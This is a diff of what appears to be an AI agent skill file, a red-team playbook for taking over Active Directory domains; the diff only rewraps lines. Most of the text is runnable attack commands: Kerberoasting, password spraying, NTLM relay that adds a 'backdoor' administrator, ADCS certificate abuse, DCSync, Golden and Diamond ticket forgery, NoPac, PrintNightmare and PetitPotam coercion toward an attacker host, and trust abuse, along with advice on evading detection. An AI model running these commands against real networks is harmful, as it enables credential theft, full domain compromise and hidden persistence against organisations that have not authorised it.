@@ -14,33 +14,51 @@ metadata:
 
 > Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed.
 
-Goal: move from **domain foothold or low-privilege credential to domain dominance** via the shortest confirmed path.
+Goal: move from **domain foothold or low-privilege credential to domain
+dominance** via the shortest confirmed path.
 
 ## When this technique applies
 
 - Shell or credential on a domain-joined host (from post-exploit-technique).
-- Valid domain user credential (from phishing, spray, NTLM relay, or credential harvest).
+- Valid domain user credential (from phishing, spray, NTLM relay, or credential
+  harvest).
 - Network access to DC ports (88/Kerberos, 389/LDAP, 445/SMB, 636/LDAPS).
 - Red team / pentest requiring AD attack path documentation.
-- Need to validate ACL-based privilege paths such as `GenericAll`, `WriteDacl`, `WriteOwner`, or `GenericWrite`.
+- Need to validate ACL-based privilege paths such as `GenericAll`, `WriteDacl`,
+  `WriteOwner`, or `GenericWrite`.
 
 ## Boundary with other skills
 
-- **Input from `post-exploit-technique`**: shell on domain host, harvested NTLM hash or plaintext.
-- **Input from `network-technique` §Case E**: NTLM relay setup (Responder + ntlmrelayx).
-- **Recon phase**: use `recon-technique` for initial attack surface mapping; this skill assumes you are inside the domain.
-- **Cracking**: NTLM/Kerberos hashes from this skill → `cracking-technique` for offline cracking.
-- **Lateral movement tooling**: `network-technique` §Case D/H for proxychains, crackmapexec basics.
+- **Input from `post-exploit-technique`**: shell on domain host, harvested NTLM
+  hash or plaintext.
+- **Input from `network-technique` §Case E**: NTLM relay setup (Responder +
+  ntlmrelayx).
+- **Recon phase**: use `recon-technique` for initial attack surface mapping;
+  this skill assumes you are inside the domain.
+- **Cracking**: NTLM/Kerberos hashes from this skill → `cracking-technique` for
+  offline cracking.
+- **Lateral movement tooling**: `network-technique` §Case D/H for proxychains,
+  crackmapexec basics.
 
 ## Initial triage
 
-Before taking action, classify the starting point and choose the shortest low-noise path.
+Before taking action, classify the starting point and choose the shortest
+low-noise path.
 
-- **Starting state**: do you have a shell on a domain host, a low-priv domain credential, relayed auth, or only network reachability?
-- **First questions**: what domain are you in, what are the lockout rules, is SMB signing enforced, is AD CS present, and what high-value principals or paths already exist?
-- **Immediate actions**: confirm domain context, collect the minimum graph/evidence needed to rank attack paths, then choose one path at a time.
-- **Tool-family direction**: start with AD graph/enumeration skills (`bloodhound`, `sharphound`, `powerview`, `enum4linux`); switch to credential attacks (`kerbrute`, `rubeus`, `impacket`) only after a path is justified; use lateral-movement tool skills (`crackmapexec`, `evil-winrm`, `impacket`) after a target and credential type are known.
-- **Escalation rule**: prefer the shortest confirmed privilege path over broad spraying or host-by-host movement.
+- **Starting state**: do you have a shell on a domain host, a low-priv domain
+  credential, relayed auth, or only network reachability?
+- **First questions**: what domain are you in, what are the lockout rules, is
+  SMB signing enforced, is AD CS present, and what high-value principals or
+  paths already exist?
+- **Immediate actions**: confirm domain context, collect the minimum
+  graph/evidence needed to rank attack paths, then choose one path at a time.
+- **Tool-family direction**: start with AD graph/enumeration skills
+  (`bloodhound`, `sharphound`, `powerview`, `enum4linux`); switch to credential
+  attacks (`kerbrute`, `rubeus`, `impacket`) only after a path is justified; use
+  lateral-movement tool skills (`crackmapexec`, `evil-winrm`, `impacket`) after
+  a target and credential type are known.
+- **Escalation rule**: prefer the shortest confirmed privilege path over broad
+  spraying or host-by-host movement.
 
 ## Agent operating model
 
@@ -68,13 +86,15 @@ OPSEC noise levels (tag every command before execution):
   LOUD     : DCSync, PSExec (creates service), BloodHound -c All, Mimikatz on host, NoPac
 ```
 
-Do not brute-force domain accounts blindly — AD lockout policies are common. Spray once with confirmed policy.
+Do not brute-force domain accounts blindly — AD lockout policies are common.
+Spray once with confirmed policy.
 
 ---
 
 ## Phase 1 — Domain enumeration
 
-Map the domain before attacking. BloodHound gives the full graph; PowerView for targeted queries.
+Map the domain before attacking. BloodHound gives the full graph; PowerView for
+targeted queries.
 
 ### No credentials yet, shell on a domain-joined *nix host
 
@@ -85,9 +105,11 @@ Bootstrap valid usernames before any other Phase 1/2 step.
 getent passwd <candidate_user>                # validate via NSS/SSSD, no auth needed
 ```
 
-With root, read the local SSSD cache directly for a full user/group list without any domain credential.
+With root, read the local SSSD cache directly for a full user/group list without
+any domain credential.
 
-→ Full technique: `references/ad-enumeration.md` §Domain user/group enumeration from a domain-joined *nix host.
+→ Full technique: `references/ad-enumeration.md` §Domain user/group enumeration
+from a domain-joined *nix host.
 
 ### BloodHound collection
 
@@ -101,14 +123,16 @@ bloodhound-python -u <user> -p <pass> -d <domain> -ns <dc_ip> -c All
 
 Import zip into BloodHound. Key queries:
 
-- **Shortest path to DA**: `Shortest Paths to Domain Admins from Owned Principals`
+- **Shortest path to DA**: `Shortest Paths to Domain Admins from Owned
+  Principals`
 - **Kerberoastable users**: `List all Kerberoastable Accounts`
 - **AS-REP roastable**: `Find AS-REP Roastable Users`
 - **Unconstrained delegation**: `Find Computers with Unconstrained Delegation`
 - **LAPS**: `Find computers where LAPS is enabled`
 - **Owned → admin paths**: mark each compromised principal as Owned
 
-See `offensive-tools/windows/bloodhound/`, `offensive-tools/windows/sharphound/`.
+See `offensive-tools/windows/bloodhound/`,
+`offensive-tools/windows/sharphound/`.
 
 ### PowerView targeted queries
 
@@ -136,7 +160,10 @@ Find-LocalAdminAccess
 
 See `offensive-tools/windows/powerview/`.
 
-Validate ACL edges before acting on them. BloodHound pathing is the starting point; live DACL confirmation prevents stale graph edges and helps choose the lowest-change proof path. Use `references/ad-acl-abuse.md` for rights-to-impact mapping and safe execution discipline.
+Validate ACL edges before acting on them. BloodHound pathing is the starting
+point; live DACL confirmation prevents stale graph edges and helps choose the
+lowest-change proof path. Use `references/ad-acl-abuse.md` for rights-to-impact
+mapping and safe execution discipline.
 
 ### enum4linux-ng (from Linux attack host)
 
@@ -158,7 +185,8 @@ See `offensive-tools/windows/enum4linux/`.
 
 ### Kerberoasting
 
-Request TGS for service accounts → crack offline. Works with any valid domain user.
+Request TGS for service accounts → crack offline. Works with any valid domain
+user.
 
 ```bash
 # impacket
@@ -171,11 +199,13 @@ impacket-GetUserSPNs domain.local/user:pass -dc-ip <dc_ip> -request -outputfile 
 hashcat -m 13100 kerberoast.txt /path/to/rockyou.txt -r rules/best64.rule
 ```
 
-High-value targets: SPN accounts with high privilege (check BloodHound → Kerberoastable).
+High-value targets: SPN accounts with high privilege (check BloodHound →
+Kerberoastable).
 
 ### AS-REP Roasting
 
-Accounts with `DONT_REQ_PREAUTH` set → get encrypted hash without authentication.
+Accounts with `DONT_REQ_PREAUTH` set → get encrypted hash without
+authentication.
 
 ```bash
 # impacket — no credentials needed
@@ -193,7 +223,8 @@ hashcat -m 18200 asrep.txt /path/to/rockyou.txt
 
 ### Password spraying
 
-Test one password across many accounts. Respects lockout — always check policy first.
+Test one password across many accounts. Respects lockout — always check policy
+first.
 
 ```bash
 # Check lockout policy before spraying
@@ -218,7 +249,9 @@ See `offensive-tools/windows/kerbrute/`, `offensive-tools/windows/trevorspray/`.
 
 ### Pre-Windows 2000 machine account exploitation
 
-Machine accounts in the "Pre-Windows 2000 Compatible Access" group have default passwords set to lowercase machine name (without trailing `$`). If the machine was never domain-joined or its password never rotated, the default still works.
+Machine accounts in the "Pre-Windows 2000 Compatible Access" group have default
+passwords set to lowercase machine name (without trailing `$`). If the machine
+was never domain-joined or its password never rotated, the default still works.
 
 ```bash
 # Identify Pre-2000 members
@@ -237,7 +270,9 @@ net rpc password 'SRV01$' 'NewPass123!' -U 'domain.local/user%pass' -S <dc_ip>
 impacket-changepasswd domain.local/'SRV01$':'srv01'@<dc_ip> -newpass 'NewPass123!'
 ```
 
-**Impact**: machine accounts often have group memberships granting gMSA read, local admin on other hosts, or constrained delegation. Check `memberOf` immediately after takeover.
+**Impact**: machine accounts often have group memberships granting gMSA read,
+local admin on other hosts, or constrained delegation. Check `memberOf`
+immediately after takeover.
 
 ### LAPS & gMSA password extraction
 
@@ -256,17 +291,20 @@ nxc ldap <dc_ip> -u 'SRV01$' -p 'NewPass123!' -d domain.local --gmsa
 
 → Full LAPS/gMSA extraction patterns: `references/ad-enumeration.md`.
 
-→ Full attack patterns, ticket abuse, delegation exploits: `references/kerberos-attacks.md`.
+→ Full attack patterns, ticket abuse, delegation exploits:
+`references/kerberos-attacks.md`.
 
 ---
 
 ## Phase 3 — NTLM relay & network poisoning
 
-Capture NTLM authentication via relay or poisoning. Highly effective in environments without SMB signing.
+Capture NTLM authentication via relay or poisoning. Highly effective in
+environments without SMB signing.
 
 ### LLMNR/NBT-NS/mDNS poisoning
 
-Passive credential capture — respond to broadcast name resolution queries to intercept NTLM hashes.
+Passive credential capture — respond to broadcast name resolution queries to
+intercept NTLM hashes.
 
 ```bash
 # Responder (Linux attack host) — full poisoning
@@ -290,11 +328,15 @@ See `offensive-tools/network/responder/`, `offensive-tools/windows/inveigh/`.
 
 ### AD-integrated DNS (ADIDNS) poisoning
 
-Unlike LLMNR/NBT-NS which are broadcast-based, ADIDNS targets unicast DNS by injecting records directly into AD-integrated zones via LDAP. Any Authenticated User can add new records (CreateChild on zone container).
+Unlike LLMNR/NBT-NS which are broadcast-based, ADIDNS targets unicast DNS by
+injecting records directly into AD-integrated zones via LDAP. Any Authenticated
+User can add new records (CreateChild on zone container).
 
-Use when: target service hostname does not exist in DNS yet, or you need targeted redirection (WSUS, SCCM, ADFS) without broadcast-level noise.
+Use when: target service hostname does not exist in DNS yet, or you need
+targeted redirection (WSUS, SCCM, ADFS) without broadcast-level noise.
 
-→ Full technique, record format, and code: `references/ad-services-abuse.md §ADIDNS Record Injection`.
+→ Full technique, record format, and code: `references/ad-services-abuse.md
+§ADIDNS Record Injection`.
 
 ### Credential hunting (Snaffler)
 
@@ -330,9 +372,11 @@ responder -I eth0 -wv
 ### Relay impact options
 
 - `-i` → interactive SMB shell on relayed session
-- `-c "net user backdoor P@ss123 /add && net localgroup Administrators backdoor /add"` → command execution
+- `-c "net user backdoor P@ss123 /add && net localgroup Administrators backdoor
+  /add"` → command execution
 - `-socks` → SOCKS proxy through relayed session (use with proxychains)
-- `--delegate-access` → Resource-Based Constrained Delegation abuse (creates computer account, gains S4U2self)
+- `--delegate-access` → Resource-Based Constrained Delegation abuse (creates
+  computer account, gains S4U2self)
 
 → Full relay chain patterns: `references/ntlm-relay.md`.
 
@@ -340,7 +384,8 @@ responder -I eth0 -wv
 
 ## Phase 4 — Certificate abuse (ADCS)
 
-Active Directory Certificate Services (ADCS) misconfigurations allow privilege escalation to DA without touching LSASS. Certipy now supports ESC1-16.
+Active Directory Certificate Services (ADCS) misconfigurations allow privilege
+escalation to DA without touching LSASS. Certipy now supports ESC1-16.
 
 ### Enumeration
 
@@ -354,7 +399,8 @@ certipy find -u <user>@domain.local -p <pass> -dc-ip <dc_ip> -vulnerable -stdout
 
 ### ESC1 — Enrollee supplies Subject Alternative Name
 
-Most common misconfiguration: template allows enrollee to specify any SAN (including DA UPN).
+Most common misconfiguration: template allows enrollee to specify any SAN
+(including DA UPN).
 
 ```bash
 # Request certificate as Domain Admin
@@ -369,7 +415,8 @@ certipy auth -pfx administrator.pfx -domain domain.local -username administrator
 
 ### ESC8 — NTLM relay to AD CS HTTP endpoint
 
-Relay NTLM auth to ADCS web enrollment → obtain certificate for domain controller → DCSync.
+Relay NTLM auth to ADCS web enrollment → obtain certificate for domain
+controller → DCSync.
 
 ```bash
 # Relay to ADCS instead of SMB
@@ -385,9 +432,12 @@ impacket-secretsdump -k -no-pass domain.local/dc$@<dc_ip>
 
 See `offensive-tools/windows/certipy/`.
 
-→ Full ESC1-15 chains, ADCS enumeration, Shadow Credentials, Golden Certificate: `references/certificate-abuse.md`.
+→ Full ESC1-15 chains, ADCS enumeration, Shadow Credentials, Golden Certificate:
+`references/certificate-abuse.md`.
 
-→ Server Auth EKU certs for TLS impersonation (rogue WSUS/SCCM/ADFS): `references/certificate-abuse.md §TLS Service Impersonation` + `references/ad-services-abuse.md §Rogue WSUS`.
+→ Server Auth EKU certs for TLS impersonation (rogue WSUS/SCCM/ADFS):
+`references/certificate-abuse.md §TLS Service Impersonation` +
+`references/ad-services-abuse.md §Rogue WSUS`.
 
 ---
 
@@ -469,7 +519,8 @@ BloodHound Cypher query for SQL admin paths:
 MATCH p1=shortestPath((u1:User)-[r1:MemberOf*1..]->(g1:Group)) MATCH p2=(u1)-[:SQLAdmin*1..]->(c:Computer) RETURN p2
 ```
 
-See `offensive-tools/windows/crackmapexec/`, `offensive-tools/windows/evil-winrm/`, `offensive-tools/windows/impacket/`.
+See `offensive-tools/windows/crackmapexec/`,
+`offensive-tools/windows/evil-winrm/`, `offensive-tools/windows/impacket/`.
 
 → Full lateral movement patterns: `references/lateral-movement-ad.md`.
 
@@ -524,7 +575,8 @@ crackmapexec smb <dc_ip> -u admin -p pass --ntds       # NTDS.dit (DA required)
 
 ### DCSync — dump all domain hashes
 
-Requires: Domain Admin, or account with `Replicating Directory Changes` + `Replicating Directory Changes All`.
+Requires: Domain Admin, or account with `Replicating Directory Changes` +
+`Replicating Directory Changes All`.
 
 ```bash
 # impacket secretsdump (from Linux)
@@ -538,7 +590,8 @@ impacket-secretsdump -k -no-pass domain.local/administrator@<dc_ip>  # with tick
 impacket-secretsdump domain.local/administrator@<dc_ip> -just-dc-user krbtgt
 ```
 
-Output: NTLM hashes for every domain user, including `krbtgt` (needed for Golden Ticket).
+Output: NTLM hashes for every domain user, including `krbtgt` (needed for Golden
+Ticket).
 
 ### Golden Ticket
 
@@ -556,7 +609,8 @@ impacket-psexec -k -no-pass domain.local/Administrator@<dc_ip>
 
 ### Silver Ticket
 
-Forge TGS for a specific service without touching DC. Requires service account hash.
+Forge TGS for a specific service without touching DC. Requires service account
+hash.
 
 ```bash
 # mimikatz — forge TGS for CIFS on target
@@ -565,7 +619,8 @@ Forge TGS for a specific service without touching DC. Requires service account h
 
 ### Diamond Ticket
 
-Modify a legitimate TGT rather than forging from scratch — stealthier than Golden Ticket. Requires `krbtgt` AES256 key + any valid user credential.
+Modify a legitimate TGT rather than forging from scratch — stealthier than
+Golden Ticket. Requires `krbtgt` AES256 key + any valid user credential.
 
 ```bash
 # Basic Diamond Ticket — request legitimate TGT, decrypt, modify PAC, re-encrypt
@@ -583,9 +638,15 @@ Modify a legitimate TGT rather than forging from scratch — stealthier than Gol
 
 ### RODC Golden Ticket / KeyList Attack
 
-Forge TGTs signed by the RODC-specific `krbtgt_XXXXX` account, or reveal a target's long-term keys via KERB-KEY-LIST-REQ — both accepted by the writable DC if the target passes the RODC's Password Replication Policy (PRP). The AES256 `krbtgt_XXXXX` key exists only in the RODC's live LSASS (never in an offline `ntds.dit` dump), and the forged/revealed ticket's `enc-part.kvno` must encode the RODC number or the writable DC rejects it.
+Forge TGTs signed by the RODC-specific `krbtgt_XXXXX` account, or reveal a
+target's long-term keys via KERB-KEY-LIST-REQ — both accepted by the writable DC
+if the target passes the RODC's Password Replication Policy (PRP). The AES256
+`krbtgt_XXXXX` key exists only in the RODC's live LSASS (never in an offline
+`ntds.dit` dump), and the forged/revealed ticket's `enc-part.kvno` must encode
+the RODC number or the writable DC rejects it.
 
-→ Full technique: `references/rodc-attacks.md` §kvno encoding, PRP setup, key extraction, Rubeus/impacket golden-ticket and KeyList commands.
+→ Full technique: `references/rodc-attacks.md` §kvno encoding, PRP setup, key
+extraction, Rubeus/impacket golden-ticket and KeyList commands.
 
 ### AD persistence
 
@@ -638,7 +699,13 @@ impacket-psexec -k -no-pass CHILD.DOMAIN.LOCAL/hacker@<parent_dc_fqdn>
 
 ### Cross-forest, external boundary (`TREAT_AS_EXTERNAL`/external trust)
 
-Built-in SIDs (512/519/544/551) are filtered, but **user-created target-domain groups with RID ≥ 1000 survive**. Inject a custom high-RID group that grants privilege (e.g. one nested in `Backup Operators`) via `impacket-ticketer -extra-sid <B_SID>-<RID>`. Two traps that look like "filtered": clock skew (`faketime`) and using `ssh -L 445` instead of a SOCKS proxy (breaks impacket SPNEGO). Payoff without a shell: `SeBackupPrivilege` remote read with `FILE_OPEN_FOR_BACKUP_INTENT` (NOT `dir`/`reg save`).
+Built-in SIDs (512/519/544/551) are filtered, but **user-created target-domain
+groups with RID ≥ 1000 survive**. Inject a custom high-RID group that grants
+privilege (e.g. one nested in `Backup Operators`) via `impacket-ticketer
+-extra-sid <B_SID>-<RID>`. Two traps that look like "filtered": clock skew
+(`faketime`) and using `ssh -L 445` instead of a SOCKS proxy (breaks impacket
+SPNEGO). Payoff without a shell: `SeBackupPrivilege` remote read with
+`FILE_OPEN_FOR_BACKUP_INTENT` (NOT `dir`/`reg save`).
 
 ### Cross-forest Kerberoasting
 
@@ -647,7 +714,8 @@ Built-in SIDs (512/519/544/551) are filtered, but **user-created target-domain g
 impacket-GetUserSPNs -target-domain OTHERFOREST.LOCAL MYFOREST.LOCAL/user:pass -request
 ```
 
-→ Full trust attack chains, external-boundary RID≥1000 bypass + SeBackup remote read, trust key abuse, SID history: `references/domain-trust-attacks.md`.
+→ Full trust attack chains, external-boundary RID≥1000 bypass + SeBackup remote
+read, trust key abuse, SID history: `references/domain-trust-attacks.md`.
 
 ---
 
@@ -655,7 +723,9 @@ impacket-GetUserSPNs -target-domain OTHERFOREST.LOCAL MYFOREST.LOCAL/user:pass -
 
 ### BadSuccessor (dMSA abuse)
 
-Escalate to any account's NT hash using only `CREATE_CHILD` on an OU. Post-patch also requires `WRITE` on the target — these rights can be held by **different actors**.
+Escalate to any account's NT hash using only `CREATE_CHILD` on an OU. Post-patch
+also requires `WRITE` on the target — these rights can be held by **different
+actors**.
 
 ```bash
 # Single actor (CREATE_CHILD on OU + WRITE on target):
@@ -668,7 +738,8 @@ bloodyAD --host <DC_IP> -d <domain> -u user -k \
 # Full pattern: references/kerberos-only-and-badsuccessor.md
 ```
 
-Output: target account's RC4/NT hash. Use for NTLM PtH (SMB/WMI) — no AES key is yielded.
+Output: target account's RC4/NT hash. Use for NTLM PtH (SMB/WMI) — no AES key is
+yielded.
 
 ### NoPac (CVE-2021-42278 + CVE-2021-42287)
 
@@ -692,7 +763,8 @@ python3 CVE-2021-34527.py domain.local/user:pass@<target> '\\<attacker_ip>\share
 python3 PetitPotam.py -u user -p pass -d domain.local <attacker_ip> <dc_ip>  # relay to ADCS ESC8
 ```
 
-→ Domain persistence, DCShadow, Golden Certificate: `references/domain-persistence.md`.
+→ Domain persistence, DCShadow, Golden Certificate:
+`references/domain-persistence.md`.
 
 ---
 
@@ -737,7 +809,8 @@ MITRE ATT&CK primary mappings:
 - NTLM relay verified: target list only includes hosts without SMB signing.
 - Certificate abuse: template vulnerability class confirmed before request.
 - DCSync: krbtgt hash validated (test decrypt with known user hash).
-- Domain trust: child domain SID and parent EA SID confirmed before ticket forging.
+- Domain trust: child domain SID and parent EA SID confirmed before ticket
+  forging.
 - Diamond Ticket: AES256 key used (RC4 triggers detection).
 - NoPac: MachineAccountQuota > 0 verified before exploitation.
 - All escalation steps documented with exact commands and timestamps.
@@ -745,26 +818,60 @@ MITRE ATT&CK primary mappings:
 
 ## Anti-patterns
 
-- Password spraying without lockout threshold check → account lockouts → detection.
-- BloodHound collection with `-c All` on large domain without rate control → logs flooded.
-- Treating DCSync hash dump as "complete" without validating krbtgt for Golden Ticket.
-- Using mimikatz directly on EDR-monitored host without evasion → immediate alert.
-- Lateral movement to every reachable host instead of targeting BloodHound DA path.
-- Golden Ticket with RC4 encryption → detectable by etype mismatch with domain policy.
-- Running Snaffler against entire domain without targeting → excessive SMB traffic.
+- Password spraying without lockout threshold check → account lockouts →
+  detection.
+- BloodHound collection with `-c All` on large domain without rate control →
+  logs flooded.
+- Treating DCSync hash dump as "complete" without validating krbtgt for Golden
+  Ticket.
+- Using mimikatz directly on EDR-monitored host without evasion → immediate
+  alert.
+- Lateral movement to every reachable host instead of targeting BloodHound DA
+  path.
+- Golden Ticket with RC4 encryption → detectable by etype mismatch with domain
+  policy.
+- Running Snaffler against entire domain without targeting → excessive SMB
+  traffic.
 - Skeleton Key on DC without confirming LSASS protection status → crash risk.
 
 ## Resources
 
-- [references/ad-enumeration.md](references/ad-enumeration.md) — BloodHound query catalog, PowerView cheatsheet, LDAP query patterns, trust enumeration, Snaffler, LLMNR/NBT-NS poisoning, credential hunting.
-- [references/ad-acl-abuse.md](references/ad-acl-abuse.md) — ACL abuse methodology: GenericAll, WriteDACL, WriteOwner, GenericWrite, shadow credentials, RBCD, and reversible proof paths.
-- [references/kerberos-attacks.md](references/kerberos-attacks.md) — Kerberoasting, AS-REP, delegation abuse (unconstrained/constrained/RBCD), Diamond Ticket, NoPac/sAMAccountName spoofing, double-hop workarounds, ticket forgery.
-- [references/kerberos-time-skew.md](references/kerberos-time-skew.md) — Load when Kerberos authentication fails with `KRB_AP_ERR_SKEW` or Clock skew too great. Covers `faketime` and `ntpdate` synchronization.
-- [references/kerberos-only-and-badsuccessor.md](references/kerberos-only-and-badsuccessor.md) — Load when NTLM is disabled for LDAP, RC4 is banned for AS-REQ, shadow credentials fail with `KDC_ERR_PADATA_TYPE_NOSUPP`, or you need to exploit BadSuccessor (dMSA) in single-actor or split-identity mode.
-- [references/ntlm-relay.md](references/ntlm-relay.md) — Relay chain setup, coercion methods, relay target selection, SOCKS relay for tool chaining.
-- [references/rodc-attacks.md](references/rodc-attacks.md) — RODC Golden Ticket and KeyList Attack: kvno encoding, PRP prerequisite, krbtgt_XXXXX extraction, forge/reveal commands and caveats.
-- [references/certificate-abuse.md](references/certificate-abuse.md) — ADCS ESC1-15 attack chains (incl. EKUwu/CVE-2024-49019), certificate auth, CA enumeration, PKINIT, shadow credentials, Golden Certificate, TLS service impersonation (non-PKINIT cert abuse for WSUS/SCCM/ADFS).
-- [references/ad-services-abuse.md](references/ad-services-abuse.md) — AD-integrated DNS (ADIDNS) record injection via LDAP, rogue WSUS server attack chain (DNS poison + TLS cert + SYSTEM exec), MS DNS record format.
-- [references/lateral-movement-ad.md](references/lateral-movement-ad.md) — Protocol × credential type matrix, WMI/DCOM/RDP/WinRM/SMB patterns, detection signatures to avoid.
-- [references/domain-trust-attacks.md](references/domain-trust-attacks.md) — Child-to-parent escalation, cross-forest external-boundary RID≥1000 ExtraSID bypass + SeBackupPrivilege remote read, cross-forest Kerberoasting, trust key abuse, SID history, Diamond Ticket with ExtraSID.
-- [references/domain-persistence.md](references/domain-persistence.md) — AdminSDHolder, Skeleton Key, SSP backdoor, DSRM abuse, DCShadow, Golden Certificate persistence.
+- [references/ad-enumeration.md](references/ad-enumeration.md) — BloodHound
+  query catalog, PowerView cheatsheet, LDAP query patterns, trust enumeration,
+  Snaffler, LLMNR/NBT-NS poisoning, credential hunting.
+- [references/ad-acl-abuse.md](references/ad-acl-abuse.md) — ACL abuse
+  methodology: GenericAll, WriteDACL, WriteOwner, GenericWrite, shadow
+  credentials, RBCD, and reversible proof paths.
+- [references/kerberos-attacks.md](references/kerberos-attacks.md) —
+  Kerberoasting, AS-REP, delegation abuse (unconstrained/constrained/RBCD),
+  Diamond Ticket, NoPac/sAMAccountName spoofing, double-hop workarounds, ticket
+  forgery.
+- [references/kerberos-time-skew.md](references/kerberos-time-skew.md) — Load
+  when Kerberos authentication fails with `KRB_AP_ERR_SKEW` or Clock skew too
+  great. Covers `faketime` and `ntpdate` synchronization.
+- [references/kerberos-only-and-badsuccessor.md](references/kerberos-only-and-badsuccessor.md)
+  — Load when NTLM is disabled for LDAP, RC4 is banned for AS-REQ, shadow
+  credentials fail with `KDC_ERR_PADATA_TYPE_NOSUPP`, or you need to exploit
+  BadSuccessor (dMSA) in single-actor or split-identity mode.
+- [references/ntlm-relay.md](references/ntlm-relay.md) — Relay chain setup,
+  coercion methods, relay target selection, SOCKS relay for tool chaining.
+- [references/rodc-attacks.md](references/rodc-attacks.md) — RODC Golden Ticket
+  and KeyList Attack: kvno encoding, PRP prerequisite, krbtgt_XXXXX extraction,
+  forge/reveal commands and caveats.
+- [references/certificate-abuse.md](references/certificate-abuse.md) — ADCS
+  ESC1-15 attack chains (incl. EKUwu/CVE-2024-49019), certificate auth, CA
+  enumeration, PKINIT, shadow credentials, Golden Certificate, TLS service
+  impersonation (non-PKINIT cert abuse for WSUS/SCCM/ADFS).
+- [references/ad-services-abuse.md](references/ad-services-abuse.md) —
+  AD-integrated DNS (ADIDNS) record injection via LDAP, rogue WSUS server attack
+  chain (DNS poison + TLS cert + SYSTEM exec), MS DNS record format.
+- [references/lateral-movement-ad.md](references/lateral-movement-ad.md) —
+  Protocol × credential type matrix, WMI/DCOM/RDP/WinRM/SMB patterns, detection
+  signatures to avoid.
+- [references/domain-trust-attacks.md](references/domain-trust-attacks.md) —
+  Child-to-parent escalation, cross-forest external-boundary RID≥1000 ExtraSID
+  bypass + SeBackupPrivilege remote read, cross-forest Kerberoasting, trust key
+  abuse, SID history, Diamond Ticket with ExtraSID.
+- [references/domain-persistence.md](references/domain-persistence.md) —
+  AdminSDHolder, Skeleton Key, SSP backdoor, DSRM abuse, DCShadow, Golden
+  Certificate persistence.
